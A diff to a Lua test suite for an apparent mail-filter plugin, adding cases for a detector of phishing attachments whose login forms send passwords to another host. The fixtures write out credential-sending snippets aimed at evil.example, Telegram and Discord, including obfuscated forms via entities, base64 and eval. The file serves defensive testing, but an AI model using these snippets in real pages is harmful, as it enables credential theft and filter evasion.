@@ -178,7 +178,7 @@ end
 -- Options of the symbol joined with spaces, '-' if it was not inserted, and
 -- those of the symbols for meta refresh and script redirects. Fourth result:
 -- the addresses added to the links of the message, fifth: what is kept for
--- gpt_custom
+-- gpt_custom, sixth: options of the symbol for login pages
 local function run(specs, opts)
   opts = opts or {}
   local callback, symbols = load_plugin(opts)
@@ -208,7 +208,8 @@ local function run(specs, opts)
   return results[opts.symbol or 'ATTACHMENT_REMOTE_SCRIPT'] or '-',
     results[opts.redirect_symbol or 'ATTACHMENT_META_REFRESH'] or '-',
     results[opts.script_redirect_symbol or 'ATTACHMENT_SCRIPT_REDIRECT'] or '-',
-    #urls > 0 and table.concat(urls, ' ') or '-', kept
+    #urls > 0 and table.concat(urls, ' ') or '-', kept,
+    results[opts.login_symbol or 'ATTACHMENT_LOGIN_FORM'] or '-'
 end
 
 local failures = 0
@@ -496,6 +497,70 @@ for what, case in pairs({
   expect('SVG, by script: ' .. what, script_redirect({ { svg = { tag = 'svg' }, source = '<svg onload="' ..
     case[2]:gsub('"', '&quot;') .. '">' .. case[1]:gsub('<(%a)', '<h:%1') .. '</svg>' } }), wanted)
 end
+
+-- Pages that ask for a password and send it to another host
+local function login(specs, opts)
+  local _, _, _, _, _, hosts = run(specs, opts)
+  return hosts
+end
+local field = '<input type="email" name="user"><input type="password" name="p">'
+local function login_form(attrs, inputs) return '<form method="post" ' .. attrs .. '>' .. (inputs or field) .. '</form>' end
+local evil_form = 'action="https://evil.example/post.php"'
+for what, case in pairs({
+  ['form'] = { login_form(evil_form), '' },
+  ['form without quotes'] = { '<FORM METHOD=POST ACTION=https://evil.example/a><INPUT NAME=x TYPE=PASSWORD></FORM>', '' },
+  ['form with entities'] = { login_form('action="&#104;ttps://evil.example/"'), '' },
+  ['named as a password'] = { login_form(evil_form, '<input type="text" placeholder="Your Password">'), '' },
+  ['field that looks like one'] = { login_form(evil_form, '<input class="k" type="text">') .. '<style>.k{-webkit-text-security:disc}</style>', '' },
+  ['address on the button'] = { login_form('', field .. '<button formaction="https://evil.example/">OK</button>'), '' },
+  ['base address'] = { '<base href="https://evil.example/x/">' .. login_form('action="post.php"'), '' },
+  ['base address, path'] = { '<base href="//x"><base href="https://evil.example">' .. login_form('action="/post.php"'), '' },
+  ['form set by a script'] = { login_form('id="f"'), 'document.getElementById("f").action="https://"+"evil.example/p"' },
+  ['form set by jQuery'] = { login_form('id="f"'), '$("#f").attr("action","https://evil.example/p")' },
+  ['form written by a script'] = { '', 'document.write("<form action=\'https://"+"evil.example/\'><input type=\'password\'></form>")' },
+  ['page in base64'] = { '', 'document.write(atob("' .. b64encode('<html><body>' .. login_form(evil_form) .. '</body></html>') .. '"))' },
+  ['field made by a script'] = { '', 'i=document.createElement("input");i.type="password";fetch("https://evil.example/",{method:"POST",body:i.value})' },
+  ['fetch'] = { field, 'b.onclick=async()=>{await fetch("https://evil.example/p",{method:"POST",body:new FormData(f)})}' },
+  ['fetch, variable'] = { field, 'const u="https://evil.example";b.onclick=function(){window.fetch(u+"/p?x="+p.value).then(r=>r.json())}' },
+  ['fetch, atob'] = { field, 'fetch(atob("' .. b64encode('https://evil.example/p') .. '"),{method:"POST"})' },
+  ['fetch in base64'] = { field, 'eval(atob("' .. b64encode('b.onclick=()=>fetch("https://evil.example/p",{method:"POST"})') .. '"))' },
+  ['fetch in pieces'] = { field, 'eval("fetch(\'https://"+"evil.example/\')")' },
+  ['XMLHttpRequest'] = { field, 'var x=new XMLHttpRequest();x.open("POST","https://evil.example/p",true);x.send(d)' },
+  ['jQuery ajax'] = { field, '$.ajax({ type: "POST", url: "https://evil.example/p", data: d })' },
+  ['jQuery ajax, address first'] = { field, '$.ajax({"url":"https://evil.example/p",type:"POST"})' },
+  ['jQuery ajax, variable'] = { field, 'var h="https://evil.example/";jQuery.ajax({dataType:"JSON",\n  url: h + "p"})' },
+  ['jQuery post'] = { field, '$.post("https://evil.example/p",{p:v},function(r){})' },
+  ['axios'] = { field, 'axios.post("https://evil.example/p",d)' },
+  ['axios, options'] = { field, 'axios({method:"post",url:"https://evil.example/p"})' },
+  ['sendBeacon'] = { field, 'navigator.sendBeacon("https://evil.example/p",d)' },
+  ['WebSocket'] = { field, 'const s=new WebSocket("wss://evil.example/p")' },
+  ['Telegram without a password'] = { '<input name="code">',
+    'const t="1:A",c=5;fetch(`https://api.telegram.org/bot${t}/sendMessage?chat_id=${c}`)', 'api.telegram.org' },
+  ['Discord without a password'] = { '', 'x=new XMLHttpRequest();x.open("POST","https://discord.com/api/webhooks/1/a")', 'discord.com' },
+  -- Nothing is sent to another host, or no password
+  ['local form'] = { login_form('action="/login"'), '', '-' },
+  ['form without an address'] = { login_form(''), '', '-' },
+  ['empty address with a base'] = { '<base href="https://evil.example/">' .. login_form('action=""'), '', '-' },
+  ['form for mail'] = { login_form('action="mailto:a@b.example"'), '', '-' },
+  ['search form'] = { login_form('action="https://shop.example/search"', '<input type="text" name="q">'), '', '-' },
+  ['newsletter form'] = { login_form('action="https://shop.example/news"', '<input type="email" name="email"><input type="submit">'), '', '-' },
+  ['hidden field'] = { login_form('action="https://shop.example/"', '<input type="hidden" name="password" value="x">'), '', '-' },
+  ['fetch without a password'] = { '<table>', 'fetch("https://data.example/chart.json").then(draw)', '-' },
+  ['password without sending'] = { field, 'if(sha(p.value)==h)show()', '-' },
+  ['password and links'] = { field .. '<a href="https://shop.example/"><img src="https://img.example/a.png">', 'open("https://shop.example/")', '-' },
+  ['form in a comment'] = { field .. '<!--' .. login_form(evil_form) .. '-->', '', '-' },
+  ['other functions'] = { field, 'map.get("https://a.example/");prefetch("https://a.example/");cache.post("https://a.example/")', '-' },
+  ['Telegram link'] = { '<a href="https://t.me/shop">Telegram</a>', '', '-' },
+  ['text about passwords'] = { '<p>Your password expires</p>' .. login_form('action="https://shop.example/"', '<input name="q">'), '', '-' },
+}) do
+  local wanted = case[3] or 'evil.example'
+  expect('HTML, login: ' .. what, login({ { scripts = {}, source = '<html>' .. case[1] .. '<script>' .. case[2] .. '</script>' } }), wanted)
+  expect('SVG, login: ' .. what, login({ { svg = { tag = 'svg' }, source = '<svg><foreignObject>' ..
+    case[1]:gsub('<(%a)', '<h:%1') .. '</foreignObject><script><![CDATA[' .. case[2] .. ']]></script></svg>' } }), wanted)
+end
+expect('login: ignored host', login({ { scripts = {}, source = login_form(evil_form) } }, { ignore_hosts = { 'evil.example' } }), '-')
+expect('login: own symbol', login({ { scripts = {}, source = login_form(evil_form) } }, { login_symbol = 'MY_LOGIN' }), 'evil.example')
+expect('login: no other symbol', table.concat({ run({ { scripts = {}, source = login_form(evil_form) } }) }, ' ', 1, 3), '- - -')
 
 -- Addresses added to the links of the message, for SURBL, URIBL and others
 local function injected(specs, opts)
@@ -833,6 +898,8 @@ for _, junk in ipairs({ '<script ', '<!--', '<!---->', '<script src="', '<script
     'x="a".split("").reverse().join("")', '.split(', 'a.split("").reverse().join("")', '=>s.split("").reverse().join("")', '[..."a"',
     'a["b"]', '["a"].reverse()',
     'for(;;){}', 'for(;;)', 'for(', 'while(1)', 'for(x of', '=f(', '=a.b(', '=(', '=(a=>', '={', 'function f(){', '=f(/*', '=-', '=a?b:',
+    'fetch(', 'fetch("//a"+', '$.ajax({url:', '$.ajax({url:"//a",', 'ajax,url:a+', '.open("POST",', '.attr("action",', '<base href=', '<input type',
+    '<input name="', '.type=', 'type : ', '"type",', '<form action="//a"><input type=password>', '<button formaction="a"', 'WebSocket("wss://a")',
     '.forEach(', '].forEach(', 'x="aa";for(;;)x=x+x;', '="a".replace(/a/g,"b")', '=[1,2].map(c=>c).join("");' }) do
   local source = string.rep(junk, 100000)
   local started = os.clock()
@@ -860,15 +927,19 @@ local function registered(opts)
   return table.concat(names, ', ')
 end
 expect('symbols and scores', registered({ symbol = 'MY_SYMBOL', score = 7, redirect_score = 4, script_redirect_score = 2 }),
-  'REMOTE_SCRIPT_CHECK, MY_SYMBOL 7, META_REFRESH 4, SCRIPT_REDIRECT 2')
+  'REMOTE_SCRIPT_CHECK, MY_SYMBOL 7, META_REFRESH 4, SCRIPT_REDIRECT 2, LOGIN_FORM 5')
 expect('symbols: remote scripts off', registered({ detect = { remote_scripts = false } }),
-  'REMOTE_SCRIPT_CHECK, META_REFRESH 5, SCRIPT_REDIRECT 3')
+  'REMOTE_SCRIPT_CHECK, META_REFRESH 5, SCRIPT_REDIRECT 3, LOGIN_FORM 5')
 expect('symbols: meta refresh off', registered({ detect = { meta_refresh = false } }),
-  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, SCRIPT_REDIRECT 3')
+  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, SCRIPT_REDIRECT 3, LOGIN_FORM 5')
 expect('symbols: one kind of script redirect left', registered({ detect = { script_redirects = false, submitted_forms = false } }),
+  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5, SCRIPT_REDIRECT 3, LOGIN_FORM 5')
+expect('symbols: login pages off', registered({ detect = { login_forms = false }, login_score = 7 }),
   'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5, SCRIPT_REDIRECT 3')
+expect('symbols: score of login pages', registered({ login_score = 7 }),
+  'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5, SCRIPT_REDIRECT 3, LOGIN_FORM 7')
 expect('symbols: all script redirects off', registered({ detect = { script_redirects = false, clicked_links = false,
-  submitted_forms = false } }), 'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5')
+  submitted_forms = false } }), 'REMOTE_SCRIPT_CHECK, REMOTE_SCRIPT 5, META_REFRESH 5, LOGIN_FORM 5')
 expect('symbols: add_symbols off', registered({ add_symbols = false }), 'REMOTE_SCRIPT_CHECK')
 
 -- Only the search for gpt_custom
@@ -892,6 +963,7 @@ local kinds = {
   script_redirects = { '<script>location="https://evil.example/x"</script>', 3, 'redirects' },
   clicked_links = { '<script>a.href="https://evil.example/x";a.click()</script>', 3, 'opened' },
   submitted_forms = { '<form action="https://evil.example/x"></form><script>f.submit()</script>', 3, 'sent' },
+  login_forms = { '<form action="https://evil.example/x"><input type="password"></form>', 6, 'logins' },
 }
 for off in pairs(kinds) do
   for what, case in pairs(kinds) do
